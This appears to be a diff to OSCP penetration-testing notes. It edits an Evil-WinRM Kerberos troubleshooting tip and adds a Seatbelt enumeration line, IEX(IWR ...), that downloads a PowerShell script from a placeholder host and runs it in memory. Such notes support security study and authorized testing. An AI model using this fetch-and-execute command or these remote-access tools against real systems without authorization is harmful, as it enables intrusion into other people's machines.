@@ -416,7 +416,7 @@ evil-winrm -i <RHOST> -r <REALM>                                                
 
 > [!warning] Evil-WinRM Kerberos pitfalls (`-r <REALM>`)
 > - **IP triggers a reverse-DNS prompt.** Kerberos needs an FQDN; passing `-i <IP>` makes Evil-WinRM offer a reverse lookup. Avoid it: add `<IP> <host>.<domain>` to `/etc/hosts` and connect by FQDN (`-i <host>.<domain>`).
-> - **`No Kerberos credentials available` / `gss_init_sec_context ... GSS_S_COMPLETE`** means the ccache is empty or expired. Recover with: `klist` (check for a TGT) → `kinit <USER>@<REALM>` (or the [[OSCP/Reference/Access-and-Transfers#Inline krb5.conf without editing /etc/krb5.conf|inline-config trick]]) → `export KRB5CCNAME=<FILE>.ccache` → retry.
+> - **`No Kerberos credentials available` / `gss_init_sec_context ... GSS_S_COMPLETE`** means the ccache is empty or expired. Recover with: `klist` (check for a TGT) → `kinit <USER>@<REALM>` (or the [[Access-and-Transfers#Inline krb5.conf without editing /etc/krb5.conf|inline-config trick]]) → `export KRB5CCNAME=<FILE>.ccache` → retry.
 
 ## Impacket reference
 
@@ -516,8 +516,9 @@ python3 passthecert.py -domain '<DOMAIN>' -dc-host '<DOMAIN>' -action 'modify_us
 ## Seatbelt
 
 ```bash
-.\Seatbelt.exe -group=system    # run system-focused checks
-.\Seatbelt.exe -group=all       # run all Seatbelt checks
+.\Seatbelt.exe -group=system    # run the system-focused checks
+.\Seatbelt.exe -group=all       # run every Seatbelt check
+IEX(IWR -UseBasicParsing http://<HOST>/Invoke-Seatbelt.ps1); Invoke-Seatbelt -Command "-group=system"  # load the PowerShell port in memory and run the system checks
 ```
 
 ## PrivescCheck
